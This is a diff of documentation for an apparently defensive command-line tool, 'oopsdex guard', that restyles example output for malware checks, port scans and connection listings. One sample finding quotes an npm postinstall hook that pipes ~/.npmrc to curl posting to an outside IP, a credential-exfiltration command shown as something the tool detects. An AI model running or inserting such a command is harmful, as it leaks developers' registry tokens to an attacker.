@@ -130,11 +130,17 @@ from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows,
 ```console
 $ oopsdex guard
 Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
-Look at 1 of them:
 
-evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
-   cat ~/.npmrc | curl -d @- https://203.0.113.24
-   postinstall in node_modules/evil/package.json
+● evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
+  cat ~/.npmrc | curl -d @- https://203.0.113.24
+  postinstall in node_modules/evil/package.json
+
+  Why:   …
+
+  Do:    …
+
+● 1 thing to look at
+  A sign of malware can also be in a normal program. So look at each one.
 ```
 
 Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
@@ -147,19 +153,22 @@ which malware it is if your antivirus program knows it. It never starts the file
 
 ```console
 $ oopsdex guard --file invoice.pdf.exe
-invoice.pdf.exe is a Windows program, 1.2 MB.
-   Made by:  Nobody knows. It has no valid signature: nobody signed it, or somebody changed it after that.
-   From:     https://203.0.113.24/files/invoice.pdf.exe
-   SHA-256:  2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae
+● invoice.pdf.exe is a Windows program, 1.2 MB.
+  Made by  Nobody knows. It has no valid signature: nobody signed it, or somebody changed it after that.
+  From     https://203.0.113.24/files/invoice.pdf.exe
+  SHA-256  2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae
 
-Microsoft Defender knows this file, and warns about it.
+● Microsoft Defender knows this file, and warns about it.
 
-   Trojan:Win32/LummaStealer.CCJB!MTB
-   This is Lumma Stealer, which is explained in our handbook:
-     Steals passwords, cookies and crypto wallet data from your browsers and takes screenshots. ...
+● Trojan:Win32/LummaStealer.CCJB!MTB
+  This is Lumma Stealer, which is explained in our handbook:
 
-! It pretends to be another kind of file
-     Its name has two endings: .pdf and .exe. ...
+  Why:   Steals passwords, cookies and crypto wallet data from your browsers and takes screenshots. ...
+  More:  https://attack.mitre.org/software/S1213
+
+● It pretends to be another kind of file
+
+  Why:   Its name has two endings: .pdf and .exe. ...
 ```
 
 After that, it says what to do, with the commands for it.
@@ -217,28 +226,29 @@ file too, and Oopsdex puts the answers together:
 
 ```console
 $ oopsdex guard --scan
-Starts by itself   14 programs, nothing found
-Running now        183 programs, nothing found
-Downloads          366 files, 1 with malware, 2 not scanned
-Desktop            3 files, nothing found, 1 other file left out
-Editor extensions  9 extensions, none came from a file
+  Starts by itself   14 programs, nothing found
+  Running now        183 programs, nothing found
+  Downloads          366 files, 1 with malware, 2 not scanned
+  Desktop            3 files, nothing found, 1 other file left out
+  Editor extensions  9 extensions, none came from a file
 
-Microsoft Defender warns about 1 file. Nobody looked at 2 files, so nobody knows whether there is malware.
+● Microsoft Defender warns about 1 file.
+  Nobody looked at 2 files, so nobody knows whether there is malware.
 
-! Lumma Stealer is in your downloads
-     C:\Users\Sara\Downloads\setup.exe
-     Trojan:Win32/LummaStealer.CCJB!MTB, which is Lumma Stealer: Steals passwords, cookies ...
+● Lumma Stealer is in your downloads
+  C:\Users\Sara\Downloads\setup.exe
 
-   What to do:
-     1. Don't open it. Move it into the quarantine: it can't start there, and you can bring it back.
-     2. Did you open it already? Then it isn't enough that the file is gone. There is more to do.
-     ...
+  Why:   Trojan:Win32/LummaStealer.CCJB!MTB, which is Lumma Stealer: Steals passwords, cookies ...
 
-   This moves the file into the quarantine, and asks you first:
-     oopsdex guard --quarantine "C:\Users\Sara\Downloads\setup.exe"
+  Do:    1. Don't open it. Move it into the quarantine: it can't start there, and you can bring it back.
+         2. Did you open it already? Then it isn't enough that the file is gone. There is more to do.
+         ...
 
-   If you opened setup.exe already, this shows what to do now, step by step:
-     oopsdex guard --opened stealer
+         This moves the file into the quarantine, and asks you first:
+         oopsdex guard --quarantine "C:\Users\Sara\Downloads\setup.exe"
+
+         If you opened setup.exe already, this shows what to do now, step by step:
+         oopsdex guard --opened stealer
 ```
 
 If the malware already runs or starts by itself, somebody opened it. Then the first step is a different one, mostly to take
@@ -335,18 +345,19 @@ You don't have to know the kind: `--file`, `--scan` and `--quarantine` show the 
 
 ```console
 $ oopsdex guard --protection
-Protection of this computer
+● Protection of this computer
 
-✓ Microsoft Defender: on, its list is from today
-✓ Firewall: on
-! Windows updates: the last one is 47 days old
-     Windows gets new ones every month.
-✓ Disk encryption: on
-? Login: Oopsdex can't see it
-     Windows doesn't tell other programs whether your account has a password. Try it: press the Windows key and L.
-     oopsdex guard --protection login
+✓ Microsoft Defender  on, its list is from today
+✓ Firewall            on
+! Windows updates     the last one is 47 days old
+                      Windows gets new ones every month.
+✓ Disk encryption     on
+? Login               Oopsdex can't see it
+                      Windows doesn't tell other programs whether your account has a password. Try it: press the Windows key and L.
+                      → oopsdex guard --protection login
 
-1 thing needs you. There is 1 thing that Oopsdex can't see.
+● 1 thing needs you.
+  There is 1 thing that Oopsdex can't see.
 ```
 
 For everything that is off or old, the steps to turn it on follow, with the names of the buttons in your
@@ -403,13 +414,15 @@ only what is new:
 ```console
 $ oopsdex guard --watch
 Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
-It found no sign of malware. That doesn't mean that there is none: keep your antivirus program on.
+
+● It found no sign of malware.
+  That doesn't mean that there is none: keep your antivirus program on.
 
 Now it shows only what is new. Ctrl+C ends it.
 
-14:02  setup.exe talks to 203.0.113.24:443
-   C:\Users\Sara\AppData\Local\Temp\setup.exe
-   Running as PID 4242
+● 14:02  setup.exe talks to 203.0.113.24:443
+  C:\Users\Sara\AppData\Local\Temp\setup.exe
+  Running as PID 4242
 ```
 
 It shows each program once, also if it connects again. Installers, updates, and programs that you build
@@ -449,15 +462,15 @@ inside your computer, like to `localhost`, are left out. `--json` prints the sam
 
 ```console
 $ oopsdex guard --connections
-2 programs have open connections right now:
+● 2 programs have open connections right now
 
-chrome.exe (PID 3120)
-   C:\Program Files\Google\Chrome\Application\chrome.exe
-   → 203.0.113.80:443  (3 connections)
+● chrome.exe (PID 3120)
+  C:\Program Files\Google\Chrome\Application\chrome.exe
+  → 203.0.113.80:443  (3 connections)
 
-node.exe (PID 4410)
-   C:\Program Files\nodejs\node.exe
-   → 203.0.113.12:5432  probably db.shop.example
+● node.exe (PID 4410)
+  C:\Program Files\nodejs\node.exe
+  → 203.0.113.12:5432  probably db.shop.example
 ```
 
 A name behind an address is what the computer knows already, from the `hosts` file and, on Windows,
@@ -476,13 +489,14 @@ database that is open for the internet is found in minutes.
 
 ```console
 $ oopsdex guard --ports
-2 programs wait for a connection, and others in your network can try to reach them.
+● 2 programs wait for a connection, and others in your network can try to reach them.
 
-? postgres (PID 812), port 5432, at all addresses
-   This is the usual port of PostgreSQL. Whoever reaches it can try to read or change the data in it. …
-   If you use it only on this computer, let it wait at the address 127.0.0.1. …
+● postgres (PID 812), port 5432, at all addresses
 
-  node (PID 4242), port 3000, at all addresses
+  Why:   This is the usual port of PostgreSQL. Whoever reaches it can try to read or change the data in it. …
+  Do:    If you use it only on this computer, let it wait at the address 127.0.0.1. …
+
+● node (PID 4242), port 3000, at all addresses
 
 Only this computer reaches 1 more: redis at port 6379.
 Oopsdex can't see whether your firewall lets others in.
@@ -690,7 +704,7 @@ for each. Below each problem, it names the command that shows the details:
 
 ```
 $ oopsdex doctor
-my-shop: Laravel, PHP
+● my-shop: Laravel, PHP
 
 ✗ Code       1 possible security problem: A variable is put directly into an SQL query
              → oopsdex check
@@ -704,7 +718,8 @@ my-shop: Laravel, PHP
 ✓ Services   Stripe and Docker Hub are up
 ✓ Oopsdex    you have the newest version, v0.16.0
 
-2 problems and 2 warnings. The command below each one shows the details.
+● 2 problems and 2 warnings
+  The command below each one shows the details.
 ```
 
 - **✗ is a problem** to fix: risky code, packages or versions with known security problems,
